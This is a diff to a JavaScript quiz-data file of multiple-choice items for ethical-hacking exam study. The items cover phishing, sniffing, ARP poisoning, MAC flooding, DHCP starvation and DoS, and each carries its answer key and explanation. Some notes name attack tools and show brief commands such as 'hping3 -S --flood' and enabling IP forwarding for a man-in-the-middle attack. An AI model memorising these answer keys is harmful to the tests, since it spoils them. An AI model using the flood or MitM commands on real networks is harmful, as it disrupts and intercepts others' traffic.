+     "note": "Careless or Negligent Insiders expose data unintentionally through human error or poor security hygiene.",
+     "id_options": [
       "GoPhish",
       "Dumpster Diving",
       "Shoulder surfing",
       "Careless / Negligent Insider"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Careless or Negligent Insiders expose data unintentionally through human error or poor security hygiene."
+     ]
     },
     {
      "number": 64,
@@ -9154,14 +10190,20 @@ window.DESCRIPTION_SOURCE = {
       "What physical access control device prevents tailgating by allowing only one person to pass through a physical door at a time via revolving security doors or dual-door airlocks?"
      ],
      "options": [
+      "Proximity Badge Reader",
+      "Turnstile Camera",
+      "Mantrap",
+      "Cable Lock"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "A Mantrap (airlock) consists of a small room with two interlocking doors where the second door cannot open until the first door closes, preventing tailgating.",
+     "id_options": [
       "Spimming",
       "Hoax",
       "Pharming",
       "Mantrap"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "A Mantrap (airlock) consists of a small room with two interlocking doors where the second door cannot open until the first door closes, preventing tailgating."
+     ]
     },
     {
      "number": 65,
@@ -9170,14 +10212,20 @@ window.DESCRIPTION_SOURCE = {
       "What open-source phishing simulation framework allows security teams to build end-to-end phishing campaigns and track click-through metrics?"
      ],
      "options": [
+      "GoPhish",
+      "King Phisher Cloud",
+      "Maltego",
+      "BeEF"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "GoPhish is a widely used open-source phishing simulation framework for testing organizational security awareness.",
+     "id_options": [
       "Whaling",
       "Chain letters",
       "GoPhish",
       "Hoax"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "GoPhish is a widely used open-source phishing simulation framework for testing organizational security awareness."
+     ]
     },
     {
      "number": 66,
@@ -9186,14 +10234,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following tactics uses malicious code to redirect users' web traffic?"
      ],
      "options": [
+      "Spear-phishing",
+      "Phishing",
+      "Spimming",
+      "Pharming"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "No explanation available",
+     "id_options": [
       "Shoulder surfing",
       "Scareware",
       "Pharming",
       "Rootkit"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "No explanation available"
+     ]
     },
     {
      "number": 67,
@@ -9832,14 +10886,20 @@ window.DESCRIPTION_SOURCE = {
       "What search engine allows security auditors to discover internet-facing industrial control systems, exposed Modbus PLCs, and unsecured MQTT brokers by searching service banners?"
      ],
      "options": [
-      "OWASP ZAP",
+      "Maltego",
+      "Censorly Maps",
       "Netcraft",
-      "LUCY",
       "Shodan"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Shodan indexes service banners across public IP addresses, making it invaluable for discovering exposed IoT and OT devices."
+     "note": "Shodan indexes service banners across public IP addresses, making it invaluable for discovering exposed IoT and OT devices.",
+     "id_options": [
+      "OWASP ZAP",
+      "Netcraft",
+      "LUCY",
+      "Shodan"
+     ]
     },
     {
      "number": 110,
@@ -9848,14 +10908,20 @@ window.DESCRIPTION_SOURCE = {
       "What specialized search engine continuously scans the entire Internet to index banner information, open ports, and device metadata for IoT devices, webcams, and SCADA systems?"
      ],
      "options": [
-      "Nbtstat",
+      "Wayback Machine",
       "Shodan",
-      "Unicornscan",
+      "Maltego",
       "Netcraft"
      ],
      "correct_index": 1,
      "origin": "description",
-     "note": "Shodan scans IP addresses globally and analyzes the banners returned by network daemons (HTTP, Telnet, SSH, SNMP, RTSP, MQTT). Security professionals use Shodan search filters (e.g., port:1883 country:\"PH\", product:\"webcam\") to discover exposed, vulnerable edge devices without launching direct active scans."
+     "note": "Shodan scans IP addresses globally and analyzes the banners returned by network daemons (HTTP, Telnet, SSH, SNMP, RTSP, MQTT). Security professionals use Shodan search filters (e.g., port:1883 country:\"PH\", product:\"webcam\") to discover exposed, vulnerable edge devices without launching direct active scans.",
+     "id_options": [
+      "Nbtstat",
+      "Shodan",
+      "Unicornscan",
+      "Netcraft"
+     ]
     }
    ]
   },
@@ -10171,14 +11237,20 @@ window.DESCRIPTION_SOURCE = {
       "Which protocol is unencrypted and transmits credentials in cleartext over port 21, making it vulnerable to passive packet sniffing?"
      ],
      "options": [
+      "SFTP",
+      "FTP",
+      "SSH",
+      "HTTPS"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "File Transfer Protocol (FTP) transmits usernames and passwords in cleartext over port 21.",
+     "id_options": [
       "Passive sniffing",
       "Physical layer",
       "FTP",
       "Network layer"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "File Transfer Protocol (FTP) transmits usernames and passwords in cleartext over port 21."
+     ]
     },
     {
      "number": 22,
@@ -10458,14 +11530,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Cisco switch security feature inspects all incoming ARP packets on untrusted ports and validates them against the DHCP Snooping Binding Database to drop forged ARP responses?"
      ],
      "options": [
+      "DHCP Snooping",
+      "IP Source Guard",
+      "Dynamic ARP Inspection (DAI)",
+      "Port Security"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Dynamic ARP Inspection (DAI) compares incoming ARP packets against trusted DHCP snooping bindings to prevent ARP poisoning attacks.",
+     "id_options": [
       "DHCP Starvation Attack",
       "Network TAP (Terminal Access Point)",
       "Trape",
       "Dynamic ARP Inspection (DAI)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Dynamic ARP Inspection (DAI) compares incoming ARP packets against trusted DHCP snooping bindings to prevent ARP poisoning attacks."
+     ]
     },
     {
      "number": 41,
@@ -10474,14 +11552,20 @@ window.DESCRIPTION_SOURCE = {
       "What mode must a network interface card (NIC) be configured in to pass ALL captured Ethernet frames directly to protocol analysis software, regardless of the destination MAC address?"
      ],
      "options": [
+      "Managed Mode",
+      "Promiscuous Mode",
+      "Monitor Mode",
+      "Access Mode"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Promiscuous Mode allows a wired network interface card to accept and pass all data frames it receives to the OS, ignoring MAC address filtering.",
+     "id_options": [
       "IEEE 802.1AE",
       "MAC flooding",
       "Promiscuous Mode",
       "Ettercap"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Promiscuous Mode allows a wired network interface card to accept and pass all data frames it receives to the OS, ignoring MAC address filtering."
+     ]
     },
     {
      "number": 42,
@@ -10490,14 +11574,20 @@ window.DESCRIPTION_SOURCE = {
       "What switch port configuration feature mirrors internal traffic passing through specified switch ports and forwards duplicate copies to a dedicated analysis port where a network sniffer is connected?"
      ],
      "options": [
+      "VTP (VLAN Trunking Protocol)",
+      "SPAN (Switched Port Analyzer)",
+      "STP (Spanning Tree Protocol)",
+      "DAI (Dynamic ARP Inspection)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "SPAN (Switched Port Analyzer) or Port Mirroring duplicates incoming/outgoing traffic from specified ports and forwards it to a designated monitoring port for analysis.",
+     "id_options": [
       "Wireshark",
       "Network TAP (Terminal Access Point)",
       "DHCP Snooping",
       "SPAN (Switched Port Analyzer)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "SPAN (Switched Port Analyzer) or Port Mirroring duplicates incoming/outgoing traffic from specified ports and forwards it to a designated monitoring port for analysis."
+     ]
     },
     {
      "number": 43,
@@ -10506,14 +11596,20 @@ window.DESCRIPTION_SOURCE = {
       "What hardware component is placed directly in-line between two network devices to passively copy incoming and outgoing physical layer signals to a network monitoring tool without introducing latency?"
      ],
      "options": [
-      "Ettercap",
-      "DHCP Snooping",
-      "IP Forwarding",
+      "Load Balancer",
+      "Network Bridge",
+      "SPAN Port",
       "Network TAP (Terminal Access Point)"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "A Network TAP (Test Access Point) is a dedicated hardware device installed directly in-line to create out-of-band copies of network traffic streams."
+     "note": "A Network TAP (Test Access Point) is a dedicated hardware device installed directly in-line to create out-of-band copies of network traffic streams.",
+     "id_options": [
+      "Ettercap",
+      "DHCP Snooping",
+      "IP Forwarding",
+      "Network TAP (Terminal Access Point)"
+     ]
     },
     {
      "number": 44,
@@ -10522,14 +11618,20 @@ window.DESCRIPTION_SOURCE = {
       "What tool is widely used on Linux systems for Layer 2 protocol attacks against DHCP, STP, CDP, and 802.1Q VLAN trunking?"
      ],
      "options": [
+      "Aircrack-ng",
+      "Responder",
+      "Hping3",
+      "Yersinia"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Yersinia is a framework designed to analyze and exploit weaknesses in Layer 2 protocols like DHCP, STP, CDP, and DTP.",
+     "id_options": [
       "DHCP starvation",
       "hping3",
       "Yersinia",
       "Wireshark"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Yersinia is a framework designed to analyze and exploit weaknesses in Layer 2 protocols like DHCP, STP, CDP, and DTP."
+     ]
     },
     {
      "number": 45,
@@ -10538,14 +11640,20 @@ window.DESCRIPTION_SOURCE = {
       "What command-line utility provides a powerful Go-based framework for executing modern MitM attacks, ARP poisoning, and credential sniffing?"
      ],
      "options": [
+      "Ettercap",
+      "Responder",
+      "Cain & Abel",
+      "Bettercap"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Bettercap is a complete, modern command-line tool designed for network MitM attacks, ARP/DNS spoofing, and credential harvesting.",
+     "id_options": [
       "Bettercap",
       "ARP (Address Resolution Protocol)",
       "Dynamic ARP Inspection (DAI)",
       "DNS poisoning"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Bettercap is a complete, modern command-line tool designed for network MitM attacks, ARP/DNS spoofing, and credential harvesting."
+     ]
     },
     {
      "number": 46,
@@ -10554,14 +11662,20 @@ window.DESCRIPTION_SOURCE = {
       "What IEEE standard provides Layer 2 encryption and data integrity for Ethernet frames between switches and routers (MACsec)?"
      ],
      "options": [
+      "IEEE 802.11i",
+      "IEEE 802.1AE",
+      "IEEE 802.1Q",
+      "IEEE 802.1X"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "IEEE 802.1AE (MACsec) specifies connectionless data confidentiality and integrity for Layer 2 Ethernet frames.",
+     "id_options": [
       "Ettercap",
       "Trape",
       "Promiscuous Mode",
       "IEEE 802.1AE"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "IEEE 802.1AE (MACsec) specifies connectionless data confidentiality and integrity for Layer 2 Ethernet frames."
+     ]
     },
     {
      "number": 47,
@@ -10570,14 +11684,20 @@ window.DESCRIPTION_SOURCE = {
       "What Wireshark feature allows an analyst to right-click a TCP packet and reconstruct the complete unencrypted stream of conversation between a client and server?"
      ],
      "options": [
+      "Apply as Filter",
+      "Follow TCP Stream",
+      "Export Objects",
+      "Conversation Statistics"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "\"Follow TCP Stream\" reassembles all data payloads transferred across a TCP connection into a single readable text window.",
+     "id_options": [
       "Always broadcast SSIDs",
       "Hubs operate at Layer 1 (Physical) and broadcast all incoming data frames out of every port",
       "Follow TCP Stream",
       "4 -> 2 -> 1 -> 3 -> 5"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "\"Follow TCP Stream\" reassembles all data payloads transferred across a TCP connection into a single readable text window."
+     ]
     },
     {
      "number": 48,
@@ -10586,14 +11706,20 @@ window.DESCRIPTION_SOURCE = {
       "Why are legacy network Hubs inherently vulnerable to passive packet sniffing?"
      ],
      "options": [
-      "Follow TCP Stream",
-      "URL parameters are stored in cleartext server access logs, browser history, and HTTP Referer headers",
-      "Always encrypt the wireless traffic with a strong encryption protocol such as WPA or WPA2",
+      "Hubs keep a MAC address table that attackers can overflow",
+      "Hubs forward frames only to the destination port without encryption",
+      "Hubs operate at Layer 3 and trust forged routes",
       "Hubs operate at Layer 1 (Physical) and broadcast all incoming data frames out of every port"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Network Hubs operate at Layer 1 (Physical layer) and repeat every incoming electrical bit out of all connected ports, allowing any attached host to passively sniff all subnet traffic."
+     "note": "Network Hubs operate at Layer 1 (Physical layer) and repeat every incoming electrical bit out of all connected ports, allowing any attached host to passively sniff all subnet traffic.",
+     "id_options": [
+      "Follow TCP Stream",
+      "URL parameters are stored in cleartext server access logs, browser history, and HTTP Referer headers",
+      "Always encrypt the wireless traffic with a strong encryption protocol such as WPA or WPA2",
+      "Hubs operate at Layer 1 (Physical) and broadcast all incoming data frames out of every port"
+     ]
     },
     {
      "number": 49,
@@ -10602,14 +11728,20 @@ window.DESCRIPTION_SOURCE = {
       "What parameter must be enabled on a Linux system (echo 1 > /proc/sys/net/ipv4/ip_forward) to allow it to route packets between a victim and gateway during an ARP MitM attack?"
      ],
      "options": [
+      "Monitor Mode",
+      "Promiscuous Mode",
+      "IP Forwarding",
+      "TCP SYN Cookies"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "IP Forwarding enables the Linux kernel to act as a router, forwarding captured packets between the victim and gateway so communication is not broken.",
+     "id_options": [
       "hping3",
       "Ettercap",
       "macof",
       "IP Forwarding"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "IP Forwarding enables the Linux kernel to act as a router, forwarding captured packets between the victim and gateway so communication is not broken."
+     ]
     },
     {
      "number": 50,
@@ -10618,14 +11750,20 @@ window.DESCRIPTION_SOURCE = {
       "What utility included in the Wireshark suite allows security analysts to perform command-line packet sniffing and automated analysis via scripts?"
      ],
      "options": [
+      "Dumpcap-only GUI (Wireshark)",
+      "mergecap",
+      "TShark",
+      "editcap"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "TShark is the command-line terminal version of Wireshark.",
+     "id_options": [
       "tcpdump",
       "Dynamic ARP Inspection (DAI)",
       "DHCP starvation",
       "TShark"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "TShark is the command-line terminal version of Wireshark."
+     ]
     },
     {
      "number": 51,
@@ -10634,14 +11772,20 @@ window.DESCRIPTION_SOURCE = {
       "What switch security feature prevents unauthorized DHCP servers from offering malicious IP configurations to clients on untrusted switch ports?"
      ],
      "options": [
+      "BPDU Guard",
+      "Port Security",
+      "Dynamic ARP Inspection",
+      "DHCP Snooping"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "DHCP Snooping filters untrusted DHCP messages and blocks unauthorized DHCP server responses.",
+     "id_options": [
       "DHCP Snooping",
       "Promiscuous Mode",
       "hping3",
       "Bettercap"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "DHCP Snooping filters untrusted DHCP messages and blocks unauthorized DHCP server responses."
+     ]
     },
     {
      "number": 52,
@@ -10650,14 +11794,20 @@ window.DESCRIPTION_SOURCE = {
       "What protocol maps Layer 3 IPv4 addresses to Layer 2 physical MAC addresses on Ethernet networks?"
      ],
      "options": [
+      "RARP (Reverse Address Resolution Protocol)",
+      "ARP (Address Resolution Protocol)",
+      "DNS (Domain Name System)",
+      "ICMP (Internet Control Message Protocol)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "ARP (Address Resolution Protocol) resolves 32-bit IPv4 addresses to 48-bit Ethernet MAC addresses.",
+     "id_options": [
       "ARP (Address Resolution Protocol)",
       "tcpdump",
       "macof",
       "Netstat"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "ARP (Address Resolution Protocol) resolves 32-bit IPv4 addresses to 48-bit Ethernet MAC addresses."
+     ]
     },
     {
      "number": 53,
@@ -10666,14 +11816,20 @@ window.DESCRIPTION_SOURCE = {
       "What command-line tool in Kali Linux allows security testers to send custom TCP/UDP/ICMP packets with forged headers to simulate DoS packet floods?"
      ],
      "options": [
+      "netstat",
+      "hping3",
+      "tcpdump",
+      "nslookup"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "hping3 is a versatile packet craft tool used to perform SYN floods, ICMP floods, and custom DoS packet generation (hping3 -S --flood).",
+     "id_options": [
       "hping3",
       "macof",
       "BetterCAP",
       "Wireshark"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "hping3 is a versatile packet craft tool used to perform SYN floods, ICMP floods, and custom DoS packet generation (hping3 -S --flood)."
+     ]
     },
     {
      "number": 54,
@@ -10682,14 +11838,20 @@ window.DESCRIPTION_SOURCE = {
       "What tool in Kali Linux allows attackers to execute automated session hijacking and ARP spoofing attacks via a graphical user interface?"
      ],
      "options": [
+      "Nikto",
+      "Nmap",
+      "Hashcat",
+      "Ettercap"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Ettercap provides a comprehensive GUI/CLI suite for ARP poisoning, packet filtering, and session hijacking.",
+     "id_options": [
       "Ettercap",
       "TShark",
       "ARP (Address Resolution Protocol)",
       "Promiscuous Mode"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Ettercap provides a comprehensive GUI/CLI suite for ARP poisoning, packet filtering, and session hijacking."
+     ]
     },
     {
      "number": 55,
@@ -10698,14 +11860,20 @@ window.DESCRIPTION_SOURCE = {
       "What utility included in Kali Linux generates spoofed ARP replies and sniffed session cookies for web application hijacking?"
      ],
      "options": [
+      "Hashcat",
+      "Nikto",
+      "Gobuster",
+      "Bettercap"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Bettercap provides modules for ARP spoofing, credential harvesting, and HTTP session manipulation.",
+     "id_options": [
       "Promiscuous Mode",
       "Bettercap",
       "DNS poisoning",
       "Netstat"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Bettercap provides modules for ARP spoofing, credential harvesting, and HTTP session manipulation."
+     ]
     },
     {
      "number": 56,
@@ -10714,14 +11882,20 @@ window.DESCRIPTION_SOURCE = {
       "Which type of attack attempts to overflow the content-addressable memory (CAM) table in an Ethernet switch?"
      ],
      "options": [
+      "Evil twin attack",
+      "DDoS attack",
+      "MAC flooding",
+      "DNS cache flooding"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "MAC address flooding attack (CAM table flooding attack) is a type of network attack where an attacker connected to a switch port floods the switch interface with very large number of Ethernet frames with different fake source MAC address.",
+     "id_options": [
       "MAC flooding",
       "IP Forwarding",
       "Bettercap",
       "Network TAP (Terminal Access Point)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "MAC address flooding attack (CAM table flooding attack) is a type of network attack where an attacker connected to a switch port floods the switch interface with very large number of Ethernet frames with different fake source MAC address."
+     ]
     },
     {
      "number": 57,
@@ -10730,14 +11904,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following is a command line packet analyzer similar to GUI-based Wireshark?"
      ],
      "options": [
+      "tcpdump",
+      "ethereal GUI",
+      "Jack the ripper",
+      "nessus"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Tcpdump is a data-network packet analyzer computer program that runs under a command-line interface. It allows the user to display TCP/IP and other packets being transmitted or received over a network to which the computer is attached. Distributed under the BSD license, tcpdump is free software. Wireshark is a free and open-source packet analyzer.",
+     "id_options": [
       "Promiscuous Mode",
       "tcpdump",
       "BetterCAP",
       "DHCP starvation"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Tcpdump is a data-network packet analyzer computer program that runs under a command-line interface. It allows the user to display TCP/IP and other packets being transmitted or received over a network to which the computer is attached. Distributed under the BSD license, tcpdump is free software. Wireshark is a free and open-source packet analyzer."
+     ]
     },
     {
      "number": 58,
@@ -10746,14 +11926,20 @@ window.DESCRIPTION_SOURCE = {
       "Which type of sniffing technique is generally referred as MiTM attack?"
      ],
      "options": [
+      "DNS Zone Transfer",
+      "MAC Flooding",
+      "ARP Poisoning",
+      "DHCP Sniffing"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "ARP Poisoning (also known as ARP spoofing) is a sniffing technique where an attacker sends fake ARP messages onto a local network. This tricks devices into associating the attacker's MAC address with the IP address of another device (like the default gateway), allowing the attacker to intercept and modify traffic — a classic Man-in-the-Middle (MiTM) attack.",
+     "id_options": [
       "Dynamic ARP Inspection (DAI)",
       "DHCP Starvation Attack",
       "ARP Poisoning",
       "DNS poisoning"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "ARP Poisoning (also known as ARP spoofing) is a sniffing technique where an attacker sends fake ARP messages onto a local network. This tricks devices into associating the attacker's MAC address with the IP address of another device (like the default gateway), allowing the attacker to intercept and modify traffic — a classic Man-in-the-Middle (MiTM) attack."
+     ]
     },
     {
      "number": 59,
@@ -10762,14 +11948,20 @@ window.DESCRIPTION_SOURCE = {
       "What network card setting must be enabled to allow packet sniffing tools (like Wireshark) to capture all frames passing over a local network segment?"
      ],
      "options": [
+      "Promiscuous Mode",
+      "Loopback Mode",
+      "Managed Mode",
+      "Full-Duplex Mode"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "By default, an Ethernet network interface controller (NIC) discards any frame whose destination MAC address does not match its own hardware address or a broadcast address. Promiscuous mode instructs the NIC driver to pass every frame directly to the operating system's packet capture engine.",
+     "id_options": [
       "Bettercap",
       "ARP (Address Resolution Protocol)",
       "Promiscuous Mode",
       "DHCP starvation"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "By default, an Ethernet network interface controller (NIC) discards any frame whose destination MAC address does not match its own hardware address or a broadcast address. Promiscuous mode instructs the NIC driver to pass every frame directly to the operating system's packet capture engine."
+     ]
     },
     {
      "number": 60,
@@ -10778,14 +11970,20 @@ window.DESCRIPTION_SOURCE = {
       "What attack against a local Ethernet switch floods the switch's Content Addressable Memory (CAM) table with thousands of fake MAC addresses?"
      ],
      "options": [
+      "ARP Spoofing (using tools like arpspoof)",
+      "VLAN Hopping (using tools like frogger)",
+      "DHCP Starvation (using tools like yersinia)",
+      "MAC Flooding (using tools like macof)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "A switch maintains a CAM table mapping MAC addresses to physical switch ports. When an attacker floods the table beyond its memory capacity (using macof), the switch enters 'fail-open' mode, broadcasting all subsequent unicast traffic to all ports, allowing the attacker to passively sniff sensitive conversations.",
+     "id_options": [
       "MAC Flooding (using tools like macof)",
       "DHCP Snooping",
       "Network TAP (Terminal Access Point)",
       "DHCP starvation"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "A switch maintains a CAM table mapping MAC addresses to physical switch ports. When an attacker floods the table beyond its memory capacity (using macof), the switch enters 'fail-open' mode, broadcasting all subsequent unicast traffic to all ports, allowing the attacker to passively sniff sensitive conversations."
+     ]
     },
     {
      "number": 61,
@@ -10794,14 +11992,20 @@ window.DESCRIPTION_SOURCE = {
       "What Layer-2 switch security feature mitigates ARP poisoning by inspecting ARP packets on untrusted ports and validating them against a trusted DHCP Snooping binding database?"
      ],
      "options": [
+      "Dynamic ARP Inspection (DAI)",
+      "IP Source Guard",
+      "Port Security",
+      "BPDU Guard"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "DAI relies on DHCP Snooping. When a client transmits an ARP reply on an untrusted switch port, DAI intercepts it and checks whether the IP-to-MAC mapping matches a valid lease in the DHCP snooping table. If the packet is spoofed, the switch drops it immediately.",
+     "id_options": [
       "IEEE 802.1AE",
       "Bettercap",
       "Promiscuous Mode",
       "Dynamic ARP Inspection (DAI)"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "DAI relies on DHCP Snooping. When a client transmits an ARP reply on an untrusted switch port, DAI intercepts it and checks whether the IP-to-MAC mapping matches a valid lease in the DHCP snooping table. If the packet is spoofed, the switch drops it immediately."
+     ]
     },
     {
      "number": 62,
@@ -10810,14 +12014,20 @@ window.DESCRIPTION_SOURCE = {
       "What network attack exhausts all available IP addresses in a DHCP server's scope pool using tools like yersinia?"
      ],
      "options": [
+      "DNS Spoofing Attack",
+      "Rogue DHCP Server Attack",
+      "ARP Poisoning Attack",
+      "DHCP Starvation Attack"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The attacker broadcasts thousands of DHCP Discover requests with randomized spoofed MAC addresses. The DHCP server leases its entire pool of addresses until the scope is depleted. The attacker then launches a Rogue DHCP server that assigns victim clients malicious DNS and default gateway settings.",
+     "id_options": [
       "DHCP Starvation Attack",
       "Wireshark",
       "IEEE 802.1AE",
       "Trape"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "The attacker broadcasts thousands of DHCP Discover requests with randomized spoofed MAC addresses. The DHCP server leases its entire pool of addresses until the scope is depleted. The attacker then launches a Rogue DHCP server that assigns victim clients malicious DNS and default gateway settings."
+     ]
     },
     {
      "number": 63,
@@ -11487,14 +12697,20 @@ window.DESCRIPTION_SOURCE = {
       "What security control guarantees that a system remains operational and accessible during a massive SYN flood DDoS attack?"
      ],
      "options": [
+      "Non-Repudiation (Digital Signatures)",
+      "Confidentiality (AES-256 Encryption)",
+      "Integrity (SHA-256 Hashing)",
+      "Availability (DDoS Scrubbing & Load Balancing)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Availability ensures systems remain accessible to authorized users despite DDoS traffic spikes or infrastructure failures.",
+     "id_options": [
       "Slowloris Attack",
       "--flood",
       "Availability (DDoS Scrubbing & Load Balancing)",
       "R-U-Dead-Yet (RUDY)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Availability ensures systems remain accessible to authorized users despite DDoS traffic spikes or infrastructure failures."
+     ]
     },
     {
      "number": 108,
@@ -11503,14 +12719,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Layer 7 DDoS attack tool keeps hundreds of HTTP connections open simultaneously by sending partial HTTP headers at slow intervals to exhaust web server thread pools?"
      ],
      "options": [
+      "hping3",
+      "Smurf",
+      "Slowloris",
+      "LOIC"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Slowloris opens multiple HTTP connections to the target web server and sends partial headers slowly to keep connections open until threads are exhausted.",
+     "id_options": [
       "DDoS attacks originate from multiple distributed systems",
       "ICMP flood",
       "Ping of death attack",
       "Slowloris"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Slowloris opens multiple HTTP connections to the target web server and sends partial headers slowly to keep connections open until threads are exhausted."
+     ]
     },
     {
      "number": 109,
@@ -11519,14 +12741,20 @@ window.DESCRIPTION_SOURCE = {
       "What TCP mechanism can be enabled on web servers to mitigate SYN flooding attacks by encoding connection parameters into the SYN-ACK sequence number without allocating memory buffers?"
      ],
      "options": [
+      "TCP Window Scaling",
+      "Rate Limiting",
+      "SYN Cookies",
+      "SYN Backlog Logging"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "SYN Cookies encode initial sequence parameters into SYN-ACK responses, delaying memory allocation until the final ACK is received.",
+     "id_options": [
       "Unicast Reverse Path Forwarding (uRPF)",
       "High Orbit Ion Cannon (HOIC)",
       "Low Orbit Ion Cannon (LOIC)",
       "SYN Cookies"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "SYN Cookies encode initial sequence parameters into SYN-ACK responses, delaying memory allocation until the final ACK is received."
+     ]
     },
     {
      "number": 110,
@@ -11535,14 +12763,20 @@ window.DESCRIPTION_SOURCE = {
       "Which DoS attack sends oversized, fragmented IP packets exceeding 65,535 bytes to crash target operating systems during packet reassembly?"
      ],
      "options": [
+      "Ping of Death",
+      "Land Attack",
+      "SYN Flood",
+      "Smurf Attack"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Ping of Death sends oversized ICMP/IP packets (>65,535 bytes) that cause buffer overflows when target OS reassembles them.",
+     "id_options": [
       "Permanent Denial-of-Service attack",
       "NetBIOS Enumerator",
       "TCP SYN Flood Attack",
       "Ping of Death"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Ping of Death sends oversized ICMP/IP packets (>65,535 bytes) that cause buffer overflows when target OS reassembles them."
+     ]
     },
     {
      "number": 111,
@@ -11551,14 +12785,20 @@ window.DESCRIPTION_SOURCE = {
       "What DoS attack vector sends IP packets where the source IP address and port are forged to match the destination IP address and port, causing the target machine to loop endlessly?"
      ],
      "options": [
-      "Permanent Denial-of-Service attack",
-      "hping3",
-      "Web Application Firewall (WAF) & Scrubbing Center",
+      "Teardrop Attack",
+      "Smurf Attack",
+      "Fraggle Attack",
       "Land Attack"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Land attack spoofs the source IP and port to be identical to the destination IP and port, forcing the OS into an infinite processing loop."
+     "note": "Land attack spoofs the source IP and port to be identical to the destination IP and port, forcing the OS into an infinite processing loop.",
+     "id_options": [
+      "Permanent Denial-of-Service attack",
+      "hping3",
+      "Web Application Firewall (WAF) & Scrubbing Center",
+      "Land Attack"
+     ]
     },
     {
      "number": 112,
@@ -11567,14 +12807,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of DoS attack targets application layer business logic (e.g., executing heavy database queries or PDF rendering requests) to exhaust CPU resources?"
      ],
      "options": [
+      "Volumetric (Layer 3) DDoS",
+      "Protocol (Layer 4) DDoS",
+      "Physical (Layer 1) DDoS",
+      "Application Layer (Layer 7) DDoS"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Application Layer (Layer 7) DDoS attacks send legitimate-looking HTTP requests that consume heavy CPU/RAM/database resources.",
+     "id_options": [
       "Smurf attack",
       "Application Layer (Layer 7) DDoS",
       "ICMP flood",
       "hping3"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Application Layer (Layer 7) DDoS attacks send legitimate-looking HTTP requests that consume heavy CPU/RAM/database resources."
+     ]
     },
     {
      "number": 113,
@@ -11583,14 +12829,20 @@ window.DESCRIPTION_SOURCE = {
       "Which Cloud-based security defense sits in front of web applications to scrub incoming DDoS traffic, block malicious HTTP requests, and challenge bots with CAPTCHA?"
      ],
      "options": [
+      "Web Application Firewall (WAF) & Scrubbing Center",
+      "Network Address Translation (NAT) Router",
+      "Network Intrusion Detection System (NIDS)",
+      "Virtual Private Network (VPN) Gateway"
+     ],
+     "correct_index": 0,
